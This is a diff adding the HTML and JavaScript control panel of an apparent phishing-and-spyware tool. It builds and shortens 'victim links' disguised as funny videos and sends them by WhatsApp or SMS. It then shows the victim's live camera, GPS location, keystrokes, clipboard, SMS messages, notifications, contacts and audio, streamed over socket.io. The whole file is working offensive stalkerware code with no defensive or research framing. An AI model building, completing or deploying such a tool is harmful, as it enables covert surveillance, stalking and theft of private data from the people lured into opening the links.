@@ -1,0 +1,123 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Control</title>
+<script src="/socket.io/socket.io.js"></script>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#0a0a0a;color:#eee;font-family:-apple-system,sans-serif;padding:16px}
+  h1{color:#0f0;font-size:22px;margin-bottom:16px}
+  .panel{background:#1a1a1a;border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px}
+  .panel h3{font-size:13px;color:#0af;margin-bottom:10px}
+  input{width:100%;padding:12px;background:#222;border:1px solid #444;border-radius:6px;color:#fff;font-size:14px;margin-bottom:8px}
+  button{background:#0f0;color:#000;border:none;padding:12px 18px;border-radius:6px;font-weight:bold;cursor:pointer;margin:4px 4px 0 0}
+  button.blue{background:#0af;color:#fff}
+  button.stop{background:#f00;color:#fff}
+  #camFrame{width:100%;max-height:320px;object-fit:cover;background:#000;border-radius:8px}
+  #map{width:100%;height:300px;border:1px solid #333;border-radius:8px}
+  pre{font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:120px;overflow:auto}
+  .live{color:#f00;font-weight:bold}
+  .link{word-break:break-all;color:#0af;background:#111;padding:8px;border-radius:4px;font-size:13px}
+  .grid{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+  @media(max-width:600px){.grid{grid-template-columns:1fr}}
+</style>
+</head>
+<body>
+<h1>🎯 CONTROL PANEL</h1>
+
+<div class="panel">
+  <h3>1. CREATE VICTIM LINK</h3>
+  <input id="victimId" value="V001">
+  <button onclick="makeLink()">🔗 GENERATE</button>
+  <div class="link" id="linkOut">—</div>
+  <button class="blue" onclick="shorten()">✂️ SHORTEN (is.gd)</button>
+</div>
+
+<div class="panel">
+  <h3>2. SEND</h3>
+  <input id="phone" placeholder="Victim phone (255712345678)">
+  <button class="blue" onclick="sendWhatsApp()">💬 WHATSAPP</button>
+  <button class="blue" onclick="sendSMS()">📱 SMS</button>
+</div>
+
+<div class="panel">
+  <h3>📷 CAMERA <span class="live" id="camLive"></span></h3>
+  <img id="camFrame" alt="Camera feed" src="images/img1.png">
+</div>
+
+<div class="panel">
+  <h3>📍 LIVE LOCATION — SATELLITE MAP <span class="live" id="locLive"></span></h3>
+  <iframe id="map" frameborder="0"></iframe>
+  <pre id="locText">Waiting for GPS…</pre>
+</div>
+
+<div class="grid">
+  <div class="panel"><h3>⌨️ KEYLOGGER</h3><pre id="keyText">—</pre></div>
+  <div class="panel"><h3>📋 CLIPBOARD</h3><pre id="clipText">—</pre></div>
+  <div class="panel"><h3>💬 SMS</h3><pre id="smsText">—</pre></div>
+  <div class="panel"><h3>🔔 NOTIFICATIONS</h3><pre id="notifText">—</pre></div>
+  <div class="panel"><h3>📞 CONTACTS</h3><pre id="contactText">—</pre></div>
+  <div class="panel"><h3>🎤 AUDIO</h3><pre id="audioText">—</pre></div>
+</div>
+
+<button onclick="location.reload()">🔄 REFRESH</button>
+<button class="stop" onclick="stop()">🛑 STOP</button>
+
+<script>
+const SERVER = location.origin;
+const VICTIM_ID = location.pathname.split('/').pop() || 'V001';
+const socket = io(SERVER);
+
+function makeLink(){
+  const id = document.getElementById('victimId').value || 'V001';
+  const link = `${SERVER}/funny/${id}`;
+  document.getElementById('linkOut').textContent = link;
+  return link;
+}
+async function shorten(){
+  const link = makeLink();
+  const r = await fetch(`${SERVER}/api/shorten`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ url: link, name: 'funny' + Math.random().toString(36).slice(2, 7) })
+  }).then(r => r.json());
+  document.getElementById('linkOut').textContent = r.short || link;
+}
+function sendWhatsApp(){
+  const phone = document.getElementById('phone').value.replace(/\D/g, '');
+  window.open(`https://wa.me/${phone}?text=${encodeURIComponent('😂 Watch this ' + makeLink())}`, '_blank');
+}
+function sendSMS(){
+  const phone = document.getElementById('phone').value.replace(/\D/g, '');
+  window.location.href = `sms:${phone}?body=${encodeURIComponent('😂 Watch this ' + makeLink())}`;
+}
+function stop(){
+  fetch(`${SERVER}/api/victim/data`, {
+    method: 'POST', headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({ victimId: VICTIM_ID, type: 'stop', data: true, ts: Date.now() })
+  });
+}
+
+// Live updates via Socket.io — NO slow refresh
+socket.emit('attacker:join', VICTIM_ID);
+socket.on('victim:data', ({ type, payload }) => {
+  if (type === 'camera') {
+    document.getElementById('camFrame').src = payload;
+    document.getElementById('camLive').textContent = '● LIVE';
+  }
+  if (type === 'location') {
+    document.getElementById('map').src =
+      `https://www.google.com/maps?q=${payload.lat},${payload.lon}&z=19&layer=c&output=embed`;
+    document.getElementById('locText').textContent =
+      `📍 ${payload.lat}, ${payload.lon} (±${payload.accuracy || '?'}m)`;
+    document.getElementById('locLive').textContent = '● LIVE';
+  }
+  if (type === 'keylog') document.getElementById('keyText').textContent += payload + ' ';
+  if (type === 'clipboard') document.getElementById('clipText').textContent = payload;
+  if (type === 'sms') document.getElementById('smsText').textContent = JSON.stringify(payload);
+  if (type === 'notifications') document.getElementById('notifText').textContent = JSON.stringify(payload);
+  if (type === 'contacts') document.getElementById('contactText').textContent = JSON.stringify(payload);
+  if (type === 'audio') document.getElementById('audioText').textContent = '🎤 ' + payload.slice(0, 80) + '…';
+});
+</script>
+</body></html>
